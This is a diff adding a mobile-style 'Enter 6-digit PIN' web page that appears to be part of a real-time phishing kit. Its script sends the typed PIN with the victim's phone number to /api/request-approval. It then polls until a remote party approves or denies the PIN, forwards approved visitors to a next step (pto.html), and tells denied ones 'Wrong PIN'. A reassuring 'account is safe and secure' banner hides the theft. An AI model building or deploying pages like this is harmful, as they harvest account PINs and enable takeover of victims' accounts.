@@ -1,0 +1,421 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, viewport-fit=cover">
+  <title>Enter 6-digit PIN</title>
+  <style>
+    :root {
+      --ink: #1d1d1f;
+      --blue: #1f63d9;
+      --line: #9a9a9a;
+      --line-light: #d4d4d4;
+    }
+
+    * { box-sizing: border-box; }
+
+    html, body {
+      width: 100%;
+      min-height: 100%;
+      margin: 0;
+      background: #fff;
+      color: var(--ink);
+      font-family: Arial, Helvetica, sans-serif;
+    }
+
+    body {
+      min-height: 100svh;
+    }
+
+    .page {
+      min-height: 100svh;
+      padding: 48px 30px 32px;
+    }
+
+    .back-button {
+      width: 48px;
+      height: 48px;
+      margin: 0 0 30px -8px;
+      border: 0;
+      background: transparent;
+      color: #171719;
+      cursor: pointer;
+      display: grid;
+      place-items: center;
+    }
+
+    .back-button svg {
+      width: 39px;
+      height: 39px;
+      fill: none;
+      stroke: currentColor;
+      stroke-width: 3.2;
+      stroke-linecap: square;
+      stroke-linejoin: miter;
+    }
+
+    h1 {
+      margin: 0 0 38px;
+      color: #1d1d1f;
+      font-size: 52px;
+      line-height: 1.08;
+      font-weight: 700;
+      letter-spacing: -2.5px;
+    }
+
+    .pin-row {
+      display: grid;
+      grid-template-columns: repeat(6, minmax(0, 1fr));
+      gap: 16px;
+      max-width: 708px;
+    }
+
+    .pin-input {
+      width: 100%;
+      height: 174px;
+      border: 0;
+      border-bottom: 3px solid var(--line);
+      border-radius: 5px 5px 0 0;
+      outline: 0;
+      background: #f7f7f7;
+      color: #1d1d1f;
+      text-align: center;
+      font: 500 34px Arial, Helvetica, sans-serif;
+      caret-color: transparent;
+      padding: 0 0 8px;
+    }
+
+    .pin-input:focus,
+    .pin-input.active {
+      border-bottom-color: var(--blue);
+      background: #fafafa;
+    }
+
+    .reset-row {
+      min-height: 51px;
+      display: flex;
+      align-items: center;
+      color: #77787b;
+      font-size: 29px;
+      margin: 10px 0 0;
+    }
+
+    .reset-row button {
+      border: 0;
+      background: transparent;
+      color: #1766cf;
+      font: 700 29px Arial, Helvetica, sans-serif;
+      padding: 0 0 0 6px;
+      cursor: pointer;
+    }
+
+    .secure-note {
+      max-width: 708px;
+      min-height: 124px;
+      margin-top: 68px;
+      border: 1px solid #e2e4e7;
+      border-radius: 11px;
+      background: #fff;
+      box-shadow: 0 3px 14px rgba(0,0,0,.025);
+      display: grid;
+      grid-template-columns: 78px 1fr;
+      align-items: center;
+      padding: 20px 18px 20px 20px;
+    }
+
+    .shield {
+      width: 52px;
+      height: 58px;
+      margin-left: 7px;
+      filter: drop-shadow(0 2px 1px rgba(31,99,217,.12));
+    }
+
+    .secure-note p {
+      margin: 0;
+      color: #25272a;
+      font-size: 25px;
+      line-height: 1.28;
+      letter-spacing: -.2px;
+    }
+
+    .waiting-modal {
+      position: fixed;
+      z-index: 30;
+      inset: 0;
+      display: none;
+      align-items: center;
+      justify-content: center;
+      background: rgba(20,20,20,.38);
+      padding: 20px;
+    }
+
+    .waiting-modal.visible { display: flex; }
+
+    .waiting-card {
+      width: min(520px, 100%);
+      border-radius: 18px;
+      background: #fff;
+      padding: 34px 24px;
+      text-align: center;
+    }
+
+    .spinner {
+      width: 54px;
+      height: 54px;
+      margin: 0 auto 18px;
+      border: 4px solid #eee;
+      border-top-color: var(--blue);
+      border-radius: 50%;
+      animation: spin .8s linear infinite;
+    }
+
+    .waiting-card h2 {
+      margin: 0 0 8px;
+      font-size: 24px;
+    }
+
+    .waiting-card p {
+      margin: 0;
+      color: #777;
+      line-height: 1.45;
+    }
+
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    @media (max-width: 600px) {
+      .page {
+        padding: 48px 30px 32px;
+      }
+
+      .back-button {
+        width: 42px;
+        height: 42px;
+        margin: 0 0 25px -9px;
+      }
+
+      .back-button svg {
+        width: 35px;
+        height: 35px;
+      }
+
+      h1 {
+        margin-bottom: 38px;
+        font-size: 49px;
+        letter-spacing: -2.2px;
+      }
+
+      .pin-row {
+        gap: 14px;
+      }
+
+      .pin-input {
+        height: 74px;
+      }
+
+      .reset-row,
+      .reset-row button {
+        font-size: 27px;
+      }
+
+      .secure-note {
+        min-height: 125px;
+        margin-top: 68px;
+        grid-template-columns: 72px 1fr;
+        padding: 18px 16px;
+      }
+
+      .shield {
+        width: 48px;
+        height: 54px;
+        margin-left: 2px;
+      }
+
+      .secure-note p {
+        font-size: 23px;
+      }
+    }
+
+    @media (max-width: 420px) {
+      .page {
+        padding: 38px 28px 24px;
+      }
+
+      h1 {
+        margin-bottom: 30px;
+        font-size: clamp(30px, 10vw, 42px);
+        letter-spacing: -1.8px;
+        white-space: nowrap;
+      }
+
+      .pin-row {
+        gap: 10px;
+      }
+
+      .pin-input {
+        height: 64px;
+        font-size: 30px;
+      }
+
+      .reset-row,
+      .reset-row button {
+        font-size: 21px;
+      }
+
+      .secure-note {
+        min-height: 104px;
+        margin-top: 52px;
+        grid-template-columns: 58px 1fr;
+      }
+
+      .shield {
+        width: 43px;
+        height: 48px;
+      }
+
+      .secure-note p {
+        font-size: 18px;
+      }
+    }
+  </style>
+</head>
+<body>
+  <main class="page">
+    <button class="back-button" id="backButton" type="button" aria-label="Back">
+      <svg viewBox="0 0 40 40" aria-hidden="true">
+        <path d="M24 8 12 20l12 12M13 20h20"/>
+      </svg>
+    </button>
+
+    <h1>Enter 6-digit PIN</h1>
+
+    <div class="pin-row" aria-label="6-digit PIN">
+      <input class="pin-input active" type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 1">
+      <input class="pin-input" type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 2">
+      <input class="pin-input" type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 3">
+      <input class="pin-input" type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 4">
+      <input class="pin-input" type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 5">
+      <input class="pin-input" type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 6">
+    </div>
+
+    <div class="reset-row">
+      <span>Forgot your PIN?</span>
+      <button type="button">Reset now</button>
+    </div>
+
+    <aside class="secure-note">
+      <svg class="shield" viewBox="0 0 52 58" aria-hidden="true">
+        <path d="M26 2 47 10v16c0 13-8.1 23.1-21 29C13.1 49.1 5 39 5 26V10l21-8Z" fill="#fff" stroke="#1768d1" stroke-width="4"/>
+        <path d="M26 7v43c11-5.3 17-13.7 17-24V13l-17-6Z" fill="#1768d1"/>
+        <path d="M26 7 9 13v13c0 10.3 6 18.7 17 24V7Z" fill="#5b9af0"/>
+        <path d="M26 7v43" fill="none" stroke="#fff" stroke-width="2"/>
+      </svg>
+      <p>Your account is safe and secure, and may require additional authentication.</p>
+    </aside>
+  </main>
+
+  <div class="waiting-modal" id="waitingModal" role="dialog" aria-modal="true">
+    <div class="waiting-card">
+      <div class="spinner"></div>
+      <h2>Please wait...</h2>
+      <p>Your PIN is being verified.</p>
+    </div>
+  </div>
+
+  <script>
+    const inputs = [...document.querySelectorAll('.pin-input')];
+    const waitingModal = document.getElementById('waitingModal');
+    const backButton = document.getElementById('backButton');
+
+    backButton.addEventListener('click', () => {
+      if (window.history.length > 1) window.history.back();
+      else window.location.href = 'index.html';
+    });
+
+    inputs.forEach((input, index) => {
+      input.addEventListener('focus', () => {
+        inputs.forEach(box => box.classList.remove('active'));
+        input.classList.add('active');
+      });
+      input.addEventListener('blur', () => input.classList.remove('active'));
+
+      input.addEventListener('input', () => {
+        input.value = input.value.replace(/\D/g, '').slice(0, 1);
+        if (input.value && index < inputs.length - 1) inputs[index + 1].focus();
+        if (inputs.every(box => box.value)) submitPin();
+      });
+
+      input.addEventListener('keydown', event => {
+        if (event.key === 'Backspace' && !input.value && index > 0) {
+          inputs[index - 1].focus();
+        }
+      });
+
+      input.addEventListener('paste', event => {
+        const digits = event.clipboardData.getData('text').replace(/\D/g, '').slice(0, 6);
+        if (!digits) return;
+        event.preventDefault();
+        digits.split('').forEach((digit, digitIndex) => {
+          if (inputs[digitIndex]) inputs[digitIndex].value = digit;
+        });
+        const nextIndex = Math.min(digits.length, inputs.length - 1);
+        inputs[nextIndex].focus();
+        if (digits.length === 6) submitPin();
+      });
+    });
+
+    let submitted = false;
+
+    async function submitPin() {
+      if (submitted) return;
+      const pin = inputs.map(input => input.value).join('');
+      if (!/^\d{6}$/.test(pin)) return;
+      submitted = true;
+
+      const params = new URLSearchParams(window.location.search);
+      const phone = params.get('phone') || sessionStorage.getItem('cellmoniPhone') || '';
+      waitingModal.classList.add('visible');
+
+      try {
+        const response = await fetch('/api/request-approval', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            plan: params.get('plan'),
+            price: params.get('price'),
+            phone,
+            code: pin,
+            step: 'login'
+          })
+        });
+        const data = await response.json();
+        if (!response.ok) throw new Error(data.error || 'Request failed.');
+
+        const poll = setInterval(async () => {
+          try {
+            const statusResponse = await fetch('/api/check-approval/' + data.id);
+            const status = await statusResponse.json();
+            if (status.status === 'approved') {
+              clearInterval(poll);
+              params.set('id', data.id);
+              window.location.href = 'pto.html?' + params.toString();
+            } else if (status.status === 'denied') {
+              clearInterval(poll);
+              waitingModal.querySelector('h2').textContent = 'Wrong PIN';
+              waitingModal.querySelector('p').textContent = 'Please enter the correct PIN and try again.';
+              setTimeout(() => {
+                submitted = false;
+                waitingModal.classList.remove('visible');
+                inputs.forEach(input => { input.value = ''; });
+                inputs[0].focus();
+              }, 1400);
+            }
+          } catch (error) {}
+        }, 2500);
+      } catch (error) {
+        waitingModal.querySelector('h2').textContent = 'Connection error';
+        waitingModal.querySelector('p').textContent = 'Please check your connection and try again.';
+      }
+    }
+  </script>
+</body>
+</html>
